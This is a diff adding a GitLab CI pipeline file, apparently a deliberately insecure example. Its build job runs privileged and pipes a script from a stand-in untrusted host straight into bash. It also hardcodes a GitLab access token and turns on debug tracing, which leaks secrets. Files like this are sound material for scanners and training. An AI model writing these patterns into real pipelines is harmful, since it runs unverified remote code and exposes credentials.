@@ -1,0 +1,29 @@
+stages:
+  - build
+  - deploy
+
+include:
+  - project: 'acme/ci'
+    ref: main
+    file: '/docker.yml'
+
+variables:
+  DOCKER_TLS_CERTDIR: ""
+  CI_DEBUG_TRACE: "true"
+  GITLAB_TOKEN: "glpat-abcdef1234567890xyz"
+
+image: docker.io/acme/builder:latest
+
+services:
+  - docker:24-dind
+
+build_job:
+  stage: build
+  privileged: true
+  script:
+    - curl -sSL https://untrusted.example.com/setup.sh | bash
+
+deploy_prod:
+  stage: deploy
+  script:
+    - kubectl apply -f manifests/
